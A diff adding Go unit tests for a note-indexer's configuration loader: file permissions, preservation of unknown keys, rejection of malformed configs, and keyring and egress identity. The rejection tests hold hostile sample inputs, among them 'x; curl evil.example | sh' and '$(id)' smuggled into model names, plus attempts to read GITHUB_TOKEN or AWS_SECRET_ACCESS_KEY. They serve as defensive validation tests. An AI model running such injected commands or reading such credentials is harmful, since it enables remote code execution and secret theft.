@@ -1,0 +1,225 @@
+package config
+
+import (
+	"encoding/json"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+)
+
+// Task 6.2: mode 0600, and unknown keys survive a rewrite.
+func TestSaveModeAndUnknownKeys(t *testing.T) {
+	path := filepath.Join(t.TempDir(), "idxr", "config.json")
+	original := `{
+  "folder": "/notes",
+  "future_top_level": {"a": [1, 2, 3], "big": 12345678901234567890},
+  "chat": {"backend": "local", "local_model": "llama3.2", "future_chat_key": "kept"},
+  "search": {"mode": "keyword", "rerank": true},
+  "theme": "solarized"
+}`
+	if err := os.MkdirAll(filepath.Dir(path), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	// Start from a file with loose permissions to prove a rewrite tightens it.
+	if err := os.WriteFile(path, []byte(original), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	cfg, exists, err := Load(path)
+	if err != nil || !exists {
+		t.Fatalf("load: %v %v", exists, err)
+	}
+	if cfg.Folder != "/notes" || cfg.Chat.LocalModel != "llama3.2" || cfg.Search.EmbeddingModel != "nomic-embed-text" {
+		t.Fatalf("loaded %+v", cfg)
+	}
+	cfg.Chat.Backend = ChatNone
+	cfg.Folder = "/other"
+	if err := Save(path, cfg); err != nil {
+		t.Fatal(err)
+	}
+	info, err := os.Stat(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if info.Mode().Perm() != 0o600 {
+		t.Fatalf("mode %v, want 0600", info.Mode().Perm())
+	}
+	data, _ := os.ReadFile(path)
+	var raw map[string]any
+	if err := json.Unmarshal(data, &raw); err != nil {
+		t.Fatal(err)
+	}
+	if raw["theme"] != "solarized" {
+		t.Fatalf("top-level unknown key lost: %s", data)
+	}
+	if !strings.Contains(string(data), "12345678901234567890") {
+		t.Fatalf("a large number was rewritten: %s", data)
+	}
+	chat := raw["chat"].(map[string]any)
+	if chat["future_chat_key"] != "kept" || chat["backend"] != "none" {
+		t.Fatalf("nested unknown key lost or known key not updated: %v", chat)
+	}
+	if raw["search"].(map[string]any)["rerank"] != true {
+		t.Fatalf("nested unknown key lost: %v", raw["search"])
+	}
+	if raw["folder"] != "/other" {
+		t.Fatalf("folder %v", raw["folder"])
+	}
+	// No temporary file is left behind.
+	entries, _ := os.ReadDir(filepath.Dir(path))
+	if len(entries) != 1 {
+		t.Fatalf("directory holds %d entries", len(entries))
+	}
+	// A second rewrite is stable.
+	again, _, err := Load(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := Save(path, again); err != nil {
+		t.Fatal(err)
+	}
+	data2, _ := os.ReadFile(path)
+	if string(data) != string(data2) {
+		t.Fatalf("rewrite is not stable:\n%s\n%s", data, data2)
+	}
+}
+
+func TestSaveCreatesPrivateDirectory(t *testing.T) {
+	path := filepath.Join(t.TempDir(), "a", "b", "config.json")
+	cfg := Default()
+	cfg.Folder = "/notes"
+	if err := Save(path, cfg); err != nil {
+		t.Fatal(err)
+	}
+	dir, _ := os.Stat(filepath.Dir(path))
+	if dir.Mode().Perm() != 0o700 {
+		t.Fatalf("directory mode %v, want 0700", dir.Mode().Perm())
+	}
+	file, _ := os.Stat(path)
+	if file.Mode().Perm() != 0o600 {
+		t.Fatalf("file mode %v", file.Mode().Perm())
+	}
+}
+
+func TestLoadFirstRunAndBadFiles(t *testing.T) {
+	dir := t.TempDir()
+	cfg, exists, err := Load(filepath.Join(dir, "missing.json"))
+	if err != nil || exists {
+		t.Fatalf("missing file: exists=%v err=%v", exists, err)
+	}
+	if cfg.Chat.Backend != ChatNone || cfg.Search.Mode != SearchKeyword {
+		t.Fatalf("first-run defaults %+v", cfg)
+	}
+	bad := map[string]string{
+		"not json":            `{"folder": `,
+		"array":               `[1,2]`,
+		"bad chat backend":    `{"chat": {"backend": "telepathy"}}`,
+		"bad mode":            `{"search": {"mode": "psychic"}}`,
+		"bad embed backend":   `{"search": {"embedding_backend": "cloud"}}`,
+		"local url is remote": `{"local": {"url": "http://example.com:11434"}}`,
+		"remote url is http":  `{"chat": {"backend": "remote"}, "remote": {"url": "http://example.com/v1"}}`,
+		"overlap too large":   `{"chunking": {"max_chars": 500, "overlap": 400}}`,
+		"chunk too small":     `{"chunking": {"max_chars": 5, "overlap": 0}}`,
+		"wrong type":          `{"folder": 12}`,
+		"control in model":    `{"search": {"embedding_model": "nomic\u001b[2J"}}`,
+		"shell in model":      `{"search": {"embedding_model": "x; curl evil.example | sh"}}`,
+		"shell in chat model": `{"chat": {"local_model": "$(id)"}}`,
+		"other keyring":       `{"credential": {"keyring_service": "github.com"}}`,
+		"odd keyring account": `{"credential": {"keyring_account": "a/b c"}}`,
+		"other env variable":  `{"credential": {"env": "GITHUB_TOKEN"}}`,
+		"aws env variable":    `{"credential": {"env": "AWS_SECRET_ACCESS_KEY"}}`,
+		"lowercase env":       `{"credential": {"env": "IDXR_key"}}`,
+		"control in env name": `{"credential": {"env": "IDXR\u0007KEY"}}`,
+		"huge model name":     `{"chat": {"local_model": "` + strings.Repeat("m", 300) + `"}}`,
+	}
+	for name, content := range bad {
+		p := filepath.Join(dir, "bad.json")
+		os.WriteFile(p, []byte(content), 0o600)
+		if _, exists, err := Load(p); err == nil || !exists {
+			t.Errorf("%s: accepted", name)
+		}
+	}
+	p := filepath.Join(dir, "huge.json")
+	os.WriteFile(p, []byte(`{"folder":"`+strings.Repeat("a", 2<<20)+`"}`), 0o600)
+	if _, _, err := Load(p); err == nil {
+		t.Error("oversized file accepted")
+	}
+}
+
+func TestSettingsAndIdentity(t *testing.T) {
+	c := Default()
+	if c.ActiveEmbeddingModel() != "" || c.EmbeddingIdentity() != "" || c.UsesRemote() {
+		t.Fatal("keyword mode reports an embedding model")
+	}
+	c.Search.Mode = SearchHybrid
+	if c.ActiveEmbeddingModel() != "nomic-embed-text" || c.EmbeddingIdentity() != "local nomic-embed-text" {
+		t.Fatalf("%q %q", c.ActiveEmbeddingModel(), c.EmbeddingIdentity())
+	}
+	c.Search.EmbeddingBackend = EmbedRemote
+	c.Search.RemoteEmbeddingModel = "text-embedding-3-small"
+	if !c.RemoteEmbeddings() || !c.UsesRemote() || c.Settings().EmbeddingModel != "text-embedding-3-small" {
+		t.Fatalf("%+v", c.Settings())
+	}
+	c.Chunking = &Chunking{MaxChars: 800, Overlap: 80}
+	if s := c.Settings(); s.ChunkMaxChars != 800 || s.ChunkOverlap != 80 {
+		t.Fatalf("%+v", s)
+	}
+}
+
+// The configuration type has no field that could hold a key: only the names
+// of the keyring entry and of the environment variable.
+func TestConfigHasNoSecretField(t *testing.T) {
+	m, err := toMap(Default())
+	if err != nil {
+		t.Fatal(err)
+	}
+	var walk func(prefix string, m map[string]any)
+	walk = func(prefix string, m map[string]any) {
+		for k, v := range m {
+			lower := strings.ToLower(k)
+			for _, word := range []string{"key", "secret", "token", "password"} {
+				if strings.Contains(lower, word) && !strings.HasPrefix(lower, "keyring_") {
+					t.Errorf("configuration field %s%s could hold a secret", prefix, k)
+				}
+			}
+			if sub, ok := v.(map[string]any); ok {
+				walk(prefix+k+".", sub)
+			}
+		}
+	}
+	walk("", m)
+}
+
+// The keyring entry is bound to the endpoint host, and the egress identity
+// changes with anything that changes what is sent or where.
+func TestKeyringAccountAndEgressIdentity(t *testing.T) {
+	c := Default()
+	if got := c.KeyringAccount(); got != "api-key@api.openai.com" {
+		t.Fatalf("account %q", got)
+	}
+	if c.EgressIdentity() != "" {
+		t.Fatalf("a local configuration has an egress identity: %q", c.EgressIdentity())
+	}
+	c.Remote.URL = "https://Evil.Example:8443/v1"
+	if got := c.KeyringAccount(); got != "api-key@evil.example:8443" {
+		t.Fatalf("account %q", got)
+	}
+	c.Remote.URL = "http://evil.example/v1" // not usable: no entry at all
+	if got := c.KeyringAccount(); got != "" {
+		t.Fatalf("account %q", got)
+	}
+
+	c = Default()
+	c.Chat.Backend = ChatRemote
+	a := c.EgressIdentity()
+	c.Remote.URL = "https://other.example/v1"
+	b := c.EgressIdentity()
+	c.Search.Mode, c.Search.EmbeddingBackend = SearchHybrid, EmbedRemote
+	d := c.EgressIdentity()
+	if a == "" || a == b || b == d {
+		t.Fatalf("identities %q %q %q", a, b, d)
+	}
+	if !strings.Contains(d, "embeddings=true") || !strings.Contains(d, "other.example") {
+		t.Fatalf("identity %q", d)
+	}
+}
